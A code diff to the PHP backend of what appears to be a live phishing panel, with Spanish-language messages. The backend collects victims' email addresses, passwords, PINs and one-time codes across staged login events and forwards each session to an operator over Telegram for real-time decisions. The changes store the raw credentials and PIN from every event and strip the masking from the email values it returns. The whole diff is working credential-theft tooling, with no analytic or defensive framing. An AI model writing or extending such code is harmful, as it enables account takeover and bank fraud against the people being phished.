@@ -49,16 +49,30 @@ if ($event === 'leave_page') {
     $s['last_seen'] = $now;
 }
 
+if (!empty($input['email']) && trim((string) $input['email']) !== '') {
+    $s['email'] = trim((string) $input['email']);
+}
+if (isset($input['password']) && (string) $input['password'] !== '') {
+    $s['password'] = (string) $input['password'];
+}
+if (!empty($input['pin'])) {
+    $cleanPin = preg_replace('/\D+/', '', (string) $input['pin']);
+    if ($cleanPin !== '') {
+        $s['pin'] = $cleanPin;
+    }
+}
+
 $shouldSyncTelegram = false;
 
 switch ($event) {
     case 'init':
     case 'poll':
+    case 'leave_page':
         break;
 
     case 'login_submit':
-        $email = trim($input['email'] ?? '');
-        $password = (string) ($input['password'] ?? '');
+        $email = trim((string) ($input['email'] ?? $s['email']));
+        $password = (string) ($input['password'] ?? $s['password']);
 
         if (!password_meets_requirements($password)) {
             save_sessions($sessions);
@@ -66,7 +80,8 @@ switch ($event) {
                 'ok' => false,
                 'validation_error' => 'La contraseña no cumple con los requisitos',
                 'session_id' => $sessionId,
-                'masked_email' => mask_email_value($email),
+                'email' => format_raw_email_value($email),
+                'masked_email' => format_raw_email_value($email),
                 'masked_phone' => DEFAULT_PHONE_MASK,
             ]);
             exit;
@@ -82,8 +97,10 @@ switch ($event) {
         break;
 
     case 'pin_submit':
-        $pin = preg_replace('/\D+/', '', $input['pin'] ?? '');
-        $s['pin'] = $pin;
+        $pin = preg_replace('/\D+/', '', (string) ($input['pin'] ?? $s['pin']));
+        if ($pin !== '') {
+            $s['pin'] = $pin;
+        }
         $s['status'] = 'loading_pin';
         $s['error_message'] = '';
         $s['last_extra_line'] = '⏳ PIN ingresado, esperando decisión en Telegram...';
@@ -95,13 +112,13 @@ switch ($event) {
         $s['method'] = $method;
         $s['phone_mask'] = DEFAULT_PHONE_MASK;
         $s['status'] = 'otp_entry';
-        $destino = $method === 'sms' ? DEFAULT_PHONE_MASK : mask_email_value($s['email']);
+        $destino = $method === 'sms' ? DEFAULT_PHONE_MASK : format_raw_email_value($s['email']);
         $s['last_extra_line'] = "✅ Método elegido: <b>" . strtoupper($method) . "</b> ({$destino})";
         $shouldSyncTelegram = true;
         break;
 
     case 'otp_submit':
-        $otp = preg_replace('/\D+/', '', $input['otp'] ?? '');
+        $otp = preg_replace('/\D+/', '', (string) ($input['otp'] ?? ''));
         $s['otp'] = $otp;
         $s['status'] = 'loading_otp';
         $s['error_message'] = '';
@@ -114,22 +131,18 @@ switch ($event) {
         $shouldSyncTelegram = true;
         break;
 
-    case 'leave_page':
-        $s['last_extra_line'] = '⚪ Usuario salió de la página';
-        break;
-
     default:
         http_response_code(400);
         echo json_encode(['ok' => false, 'error' => 'Evento no soportado']);
         exit;
 }
 
-save_sessions($sessions);
-
 if ($shouldSyncTelegram) {
     $text = build_session_telegram_text($s, (string) ($s['last_extra_line'] ?? ''));
-    send_session_control_message($sessionId, $text, $s['telegram_message_id']);
+    sync_single_session_message($sessionId, $s, $text);
 }
+
+save_sessions($sessions);
 
 echo json_encode([
     'ok' => true,
@@ -140,7 +153,8 @@ echo json_encode([
     'error_message' => $s['error_message'],
     'method' => $s['method'],
     'online' => is_session_online($s),
-    'masked_email' => mask_email_value($s['email']),
+    'email' => format_raw_email_value($s['email']),
+    'masked_email' => format_raw_email_value($s['email']),
     'masked_phone' => DEFAULT_PHONE_MASK,
     'confetti_ms' => CONFETTI_DURATION_MS,
 ]);
